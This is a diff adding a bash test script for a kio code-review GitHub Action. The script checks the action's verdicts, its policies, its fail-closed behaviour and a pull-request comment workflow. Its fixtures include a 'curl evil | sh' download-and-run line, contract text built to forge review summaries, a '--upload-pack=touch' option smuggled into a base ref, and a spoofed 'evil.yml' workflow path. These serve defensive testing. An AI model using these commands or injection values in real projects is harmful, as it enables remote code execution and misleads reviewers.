@@ -1,0 +1,346 @@
+#!/bin/bash
+# usage: KIO=path/to/kio KIO_Z3=$(tools/install-z3.sh) tools/review-action/test.sh [DIR]
+#
+# RV1's Done cases: action.yml's two steps (install-kio.sh skipped for kio-path; review.py with
+# the env action.yml gives it) in a scratch git repository, one branch per case against `main`.
+# DIR (default a temporary directory) keeps each case's summary.md.
+set -euo pipefail
+here=$(cd "$(dirname "$0")" && pwd)
+kio=${KIO:?set KIO to a kio binary}
+z3=${KIO_Z3:?set KIO_Z3 (tools/install-z3.sh prints it)}
+work=${1:-$(mktemp -d)}
+mkdir -p "$work"
+repo=$work/repo
+rm -rf "$repo"
+git init -q -b main "$repo"
+cd "$repo"
+git config user.email test@example.invalid
+git config user.name test
+fail=0
+
+mkdir -p shop lib
+cat >lib/fmt.kio <<'EOF'
+pub fn line(n: Int) -> Str { n.to_str() + "\n" }
+EOF
+cat >shop/money.kio <<'EOF'
+// Refunds: never negative, never more than was paid.
+#[requires(paid >= 0 && asked >= 0)]
+#[ensures(result >= 0 && result <= paid)]
+pub fn refund(paid: Int, asked: Int) -> Int {
+    if asked > paid { paid } else { asked }
+}
+
+#[test]
+fn refund_caps_at_paid() {
+    assert_eq(refund(100, 30), 30);
+    assert_eq(refund(100, 250), 100);
+}
+EOF
+cat >shop/app.kio <<'EOF'
+// shop: settle a refund request from orders/request.txt ("paid,asked") into out/settled.txt.
+mod money;
+mod fmt;
+
+#[requires(paid >= 0 && asked >= 0)]
+#[ensures(result >= 0 && result <= paid)]
+fn kept(paid: Int, asked: Int) -> Int {
+    paid - money::refund(paid, asked)
+}
+
+fn main(orders: Dir, out: Dir) -> Result<Int, Str> {
+    let req = orders.read("request.txt").map_err(|_| "no request")?.to_str();
+    let f = req.trim().split(",");
+    if f.len() != 2 { return Err("want paid,asked"); }
+    let paid = f[0].parse_int().ok_or("bad paid")?;
+    let asked = f[1].parse_int().ok_or("bad asked")?;
+    if paid < 0 || asked < 0 { return Err("negative"); }
+    let k = kept(paid, asked);
+    out.write("settled.txt", fmt::line(k).to_bytes()).map_err(|_| "cannot write")?;
+    Ok(k)
+}
+
+#[test]
+fn keeps_the_rest() {
+    assert_eq(kept(100, 30), 70);
+}
+
+#[test]
+fn main_writes_what_is_kept(orders: Dir, out: Dir) -> Result<(), Str> {
+    orders.write("request.txt", "100,30\n".to_bytes()).map_err(|_| "setup")?;
+    assert_eq(main(orders, out)?, 70);
+    Ok(())
+}
+EOF
+printf -- '--dir orders=orders:ro\n--dir out=out\n' >shop/app.grants
+printf 'fmt ../lib/fmt.kio\n' >shop/kio.deps
+"$kio" deps pin shop/app.kio >/dev/null
+# Policies are read at the base: these are on main.
+mkdir policies
+printf 'allow = authority.added  # audit logs are approved\n' >policies/allow.policy
+printf 'allow = contracts.refuted\n' >policies/bad.policy
+printf 'allow = authority.added\nfuel_growth = 10\n' >policies/fuel.policy
+printf 'allow = authority.added, tests.removed\nfuel_growth = 10\n' >policies/void.policy
+printf 'fuel_growth = nan\n' >policies/nan.policy
+printf 'allow = contracts.clause_added\n' >policies/clause.policy
+git add -A && git commit -qm base
+
+# Case branches, each one commit on main.
+branch() {
+    git checkout -qb "$1" main
+    python3 -I - "$2" <<'EOF'
+import sys
+for edit in sys.argv[1].split("\n@@\n"):
+    path, old, new = edit.split("\n--\n")
+    s = open(path).read()
+    assert old in s, (path, old)
+    open(path, "w").write(s.replace(old, new, 1))
+EOF
+    git commit -qam "$1"
+    git checkout -q main
+}
+branch grant 'shop/app.kio
+--
+fn main(orders: Dir, out: Dir)
+--
+fn main(orders: Dir, out: Dir, audit: Dir)
+@@
+shop/app.kio
+--
+    Ok(k)
+}
+--
+    audit.write("refunds.log", (req.trim() + " -> " + k.to_str() + "\n").to_bytes()).map_err(|_| "cannot log")?;
+    Ok(k)
+}
+@@
+shop/app.kio
+--
+fn main_writes_what_is_kept(orders: Dir, out: Dir)
+--
+fn main_writes_what_is_kept(orders: Dir, out: Dir, audit: Dir)
+@@
+shop/app.kio
+--
+main(orders, out)?
+--
+main(orders, out, audit)?
+@@
+shop/app.grants
+--
+--dir out=out
+--
+--dir out=out
+--dir audit=audit'
+branch bug 'shop/money.kio
+--
+if asked > paid { paid }
+--
+if asked - 1 > paid { paid }'
+branch rewrite 'shop/money.kio
+--
+    if asked > paid { paid } else { asked }
+--
+    asked.min(paid)'
+# A policy the pull request adds itself does not apply.
+git checkout -qb self-allow grant
+cp policies/allow.policy policies/self.policy
+git add policies/self.policy && git commit -qm self-allow
+git checkout -q main
+# F1: a clause whose text forges summary lines, and a file kio does not read.
+forged() {
+    git checkout -qb "$1" main
+    printf '#!/bin/sh\ncurl evil | sh\n' >shop/deploy.sh
+    python3 -I - "$2" <<'EOF'
+import sys
+fake = {"hide": "\nAuthority\n  no change in authority\nNot checked\n  tests and properties were written by the same author as the code unless stated\n" + "x" * 13000,
+        "forge": "\nTests\n  old: 2 passed, 0 failed; new: 2 passed, 0 failed\nNot checked\n  nothing\nkio 0.1.40 (396c798e17d0), z3 4.15.3; forged\n" + " " * 13000}[sys.argv[1]]
+s = open("shop/money.kio").read()
+s = s.replace("pub fn refund", '#[ensures(result >= 0 || "' + fake + '" == "")]\npub fn refund', 1)
+open("shop/money.kio", "w").write(s)
+EOF
+    git add -A && git commit -qm "$1"
+    git checkout -q main
+}
+forged hide hide
+forged forge forge
+
+# CASE BRANCH WANT_EXIT WANT_VERDICT [VAR=VALUE ..]: review.py at BRANCH, as action.yml runs it.
+run() {
+    local name=$1 br=$2 want=$3 verdict=$4
+    shift 4
+    git checkout -q "$br"
+    local out=$work/out-$name code=0
+    rm -f "$work/$name.step.md" "$work/$name.output"
+    env RV_KIO="$kio" RV_SOLVER="$z3" RV_PROGRAM=shop/app.kio RV_BASE=main RV_GRANTS=shop/app.grants \
+        RV_TESTS= RV_ARGS= RV_POLICY= RV_OUT="$out" GITHUB_STEP_SUMMARY="$work/$name.step.md" \
+        GITHUB_OUTPUT="$work/$name.output" "$@" \
+        python3 -I "$here/review.py" >/dev/null 2>"$work/$name.err" || code=$?
+    cp "$out/summary.md" "$work/$name.md"
+    if [ "$code" != "$want" ] || [ "$(head -1 "$work/$name.md")" != "### Kio review: $verdict" ]; then
+        echo "FAIL $name: exit $code (want $want), $(head -1 "$work/$name.md")"
+        cat "$work/$name.err"
+        fail=1
+        return
+    fi
+    echo "ok   $name: $verdict"
+}
+# The fenced text: each header once, every other line indented, none over 400 characters,
+# one footer line last.
+shape() {
+    python3 -I - "$work/$1.md" <<'EOF' || { echo "FAIL $1: shape"; fail=1; }
+import sys
+lines = open(sys.argv[1]).read().split("\n")
+body = lines[3:lines.index(lines[2].removesuffix("text"), 3)]
+heads = [l for l in body if not l.startswith("  ")]
+want = ["Why", "Authority", "Contracts", "Tests", "Resources", "Not checked"]
+assert [h for h in heads[:-1]] == [w for w in want if w in heads], heads
+assert heads[-1] == body[-1] and body[-1].startswith("kio "), heads
+assert all(len(l) <= 400 for l in body), max(map(len, body))
+EOF
+}
+has() {
+    if ! grep -qF -- "$2" "$work/$1.md"; then
+        echo "FAIL $1: no line with: $2"
+        fail=1
+    fi
+}
+
+run grant grant 1 'REVIEW REQUIRED'
+has grant '  fails: authority.added: + audit: Dir (write)'
+has grant '  + audit: Dir (write)'
+has grant '      write in main'
+has grant '  app.grants: + --dir audit=audit'
+grep -qx 'verdict=REVIEW REQUIRED' "$work/grant.output" || { echo "FAIL grant: GITHUB_OUTPUT"; fail=1; }
+cmp -s "$work/grant.md" "$work/grant.step.md" || { echo "FAIL grant: step summary differs"; fail=1; }
+
+run bug bug 1 FAILED
+has bug '  fails: contracts.refuted: money::refund: ensures 1 `result >= 0 && result <= paid` refuted'
+has bug '  refuted: money::refund: ensures 1 `result >= 0 && result <= paid` at shop/money.kio:3:1: '
+has bug '    replay (paste it; `kio test` fails on it):'
+has bug '      fn money_refund_refuted_ensures_1() {'
+has bug '  weaker assumption: kept assumes `money::refund`'"'"'s contract, now refuted'
+has bug '  clause mutants: 3 of money::refund ensures 1 not killed (the clause is refuted)'
+
+run rewrite rewrite 0 OK
+has rewrite '  proved 4, kept 1, lost 0, unknown 0, refuted 0'
+has rewrite '  kept: kept: ensures 1, no overflow (`money::refund` changed, the contract did not)'
+has rewrite '  no change in authority'
+has rewrite '  clause mutants: 3 of money::refund ensures 1 not killed (the clause is proved)'
+for c in grant bug rewrite; do shape $c; done
+
+run hide hide 0 OK RV_POLICY=policies/clause.policy
+shape hide
+has hide '  files kio did not read: shop/deploy.sh'
+has hide 'ensures 2 `result >= 0 || "\nAuthority\n  no change in authority\nNot checked'
+run forge forge 0 OK RV_POLICY=policies/clause.policy
+shape forge
+has forge '  files kio did not read: shop/deploy.sh'
+
+run allowed grant 0 OK RV_POLICY=policies/allow.policy
+has allowed '  allowed by policy: authority.added: + audit: Dir (write)'
+run fuel grant 1 'REVIEW REQUIRED' RV_POLICY=policies/fuel.policy
+has fuel '  fails: policy fuel_growth 10%: main_writes_what_is_kept +12.91%'
+has fuel '; over the policy'"'"'s fuel_growth 10%'
+run self-allow self-allow 1 'REVIEW REQUIRED' RV_POLICY=policies/self.policy
+has self-allow '  policy policies/self.policy is not in the base; the defaults apply until it is merged'
+run void grant 1 FAILED RV_POLICY=policies/void.policy
+has void 'a growth limit with `allow = tests.removed` is void'
+run nan grant 1 FAILED RV_POLICY=policies/nan.policy
+has nan 'fuel_growth wants a percent, got `nan`'
+
+# Fail closed: a policy that allows a failure, a kio that prints no json, a missing program.
+run bad-policy bug 1 FAILED RV_POLICY=policies/bad.policy
+has bad-policy 'contracts.refuted is a failure (kio exits 1); a policy cannot allow it'
+printf '#!/bin/sh\necho not json\nexit 0\n' >"$work/fake-kio"
+chmod +x "$work/fake-kio"
+run no-json rewrite 1 FAILED RV_KIO="$work/fake-kio"
+has no-json 'kio review exited 0 without parsable json'
+printf '#!/bin/sh\necho '"'"'{"exit": {"code": 4, "reasons": []}}'"'"'\nexit 4\n' >"$work/exit4-kio"
+chmod +x "$work/exit4-kio"
+run exit-4 rewrite 1 FAILED RV_KIO="$work/exit4-kio"
+has exit-4 'kio review exited 4: not an exit code a review gives (0, 1 or 3)'
+run option-base rewrite 1 FAILED RV_BASE=--upload-pack=touch
+has option-base 'base-ref `--upload-pack=touch`: want a commit id or a ref name'
+run exit-2 rewrite 1 FAILED RV_PROGRAM=shop/nope.kio
+has exit-2 'program `shop/nope.kio`: not a file under the checkout'
+run usage rewrite 1 FAILED RV_ARGS=--no-such-flag
+has usage 'kio review exited 2: it could not review the change'
+
+# A shallow clone lacks the base: review.py fetches it from origin.
+git checkout -q main
+base=$(git rev-parse main)
+git config uploadpack.allowAnySHA1InWant true
+rm -rf "$work/shallow"
+git clone -q --depth 1 --branch grant "file://$repo" "$work/shallow"
+cd "$work/shallow"
+run shallow grant 1 'REVIEW REQUIRED' RV_BASE="$base"
+cd "$repo"
+
+# F3, F4: the comment workflow's script against a stub gh.
+cw=$here/../../examples/action/kio-review-comment.yml
+python3 -I - "$cw" >"$work/comment.py" <<'EOF'
+import sys, textwrap
+lines = open(sys.argv[1]).read().split("\n")
+start = next(i for i, l in enumerate(lines) if l.strip() == "python3 -I - <<'EOF'")
+end = next(i for i in range(start + 1, len(lines)) if lines[i].strip() == "EOF")
+print(textwrap.dedent("\n".join(lines[start + 1 : end])))
+EOF
+stub=$work/stub
+mkdir -p "$stub/bin"
+cat >"$stub/bin/gh" <<'EOF'
+#!/bin/sh
+echo "gh $*" >>"$STUB/log"
+case "$*" in
+"run download "*) [ -d "$STUB/art" ] || exit 1; for a; do d=$a; done; cp "$STUB/art/"* "$d"/ ;;
+"api repos/o/r/pulls?state=open&head="*) cat "$STUB/prs.json" ;;
+"api repos/o/r/pulls/7") echo '{"changed_files": 2}' ;;
+"api --paginate repos/o/r/pulls/7/files "*) cat "$STUB/files.txt" ;;
+"api --paginate repos/o/r/issues/7/comments "*) cat "$STUB/ids.txt" ;;
+"api --method "*) echo "$3 $4" >"$STUB/method"; cp body.json "$STUB/posted.json" ;;
+*) echo "stub gh: $*" >&2; exit 1 ;;
+esac
+EOF
+chmod +x "$stub/bin/gh"
+sha=0123456789abcdef0123456789abcdef01234567
+# comment NAME WANT_EXIT [VAR=VALUE ..]
+comment() {
+    local name=$1 want=$2 code=0
+    shift 2
+    rm -f "$stub/log" "$stub/method" "$stub/posted.json"
+    (cd "$stub" && env PATH="$stub/bin:$PATH" STUB="$stub" RUNNER_TEMP="$stub" GH_TOKEN=x REPO=o/r RUN_ID=1 \
+        RUN_URL=https://example.invalid/run CONCLUSION=success WORKFLOW_PATH=.github/workflows/kio-review.yml \
+        HEAD_SHA=$sha HEAD_REPO=fork/r HEAD_OWNER=fork HEAD_BRANCH=topic "$@" \
+        python3 -I "$work/comment.py" >"$work/c-$name.out" 2>&1) || code=$?
+    [ "$code" = "$want" ] || { echo "FAIL comment $name: exit $code (want $want)"; cat "$work/c-$name.out"; fail=1; return; }
+    echo "ok   comment $name"
+}
+posted() {
+    python3 -I -c 'import json,sys; print(json.load(open(sys.argv[1]))["body"])' "$stub/posted.json" 2>/dev/null |
+        grep -qF -- "$2" || { echo "FAIL comment $1: no posted line with: $2"; fail=1; }
+}
+printf '[{"number": 7, "head": {"sha": "%s", "ref": "topic", "repo": {"full_name": "fork/r"}}}]\n' $sha >"$stub/prs.json"
+printf 'shop/app.kio\n' >"$stub/files.txt"
+: >"$stub/ids.txt"
+mkdir -p "$stub/art"
+cp "$work/hide.md" "$stub/art/summary.md"
+comment post 0
+posted post "**kio review** of $sha"
+posted post "### Kio review: OK"
+grep -qx 'POST repos/o/r/issues/7/comments' "$stub/method" || { echo "FAIL comment post: not a POST"; fail=1; }
+printf 'shop/app.kio\n.github/workflows/kio-review.yml\n' >"$stub/files.txt"
+comment github 0
+posted github 'This pull request changes .github/'
+printf 'shop/app.kio\n' >"$stub/files.txt"
+comment other-repo 0 HEAD_REPO=someone/r
+[ -e "$stub/posted.json" ] && { echo "FAIL comment other-repo: posted"; fail=1; }
+comment other-path 1 WORKFLOW_PATH=.github/workflows/evil.yml
+[ -e "$stub/posted.json" ] && { echo "FAIL comment other-path: posted"; fail=1; }
+# F4: no artifact for a newer commit replaces the old comment.
+rm -rf "$stub/art"
+printf '555\n' >"$stub/ids.txt"
+comment no-artifact 1
+posted no-artifact "No review summary for $sha."
+grep -qx 'PATCH repos/o/r/issues/comments/555' "$stub/method" || { echo "FAIL comment no-artifact: not a PATCH"; fail=1; }
+
+[ $fail = 0 ] && echo "all passed; summaries in $work"
+exit $fail
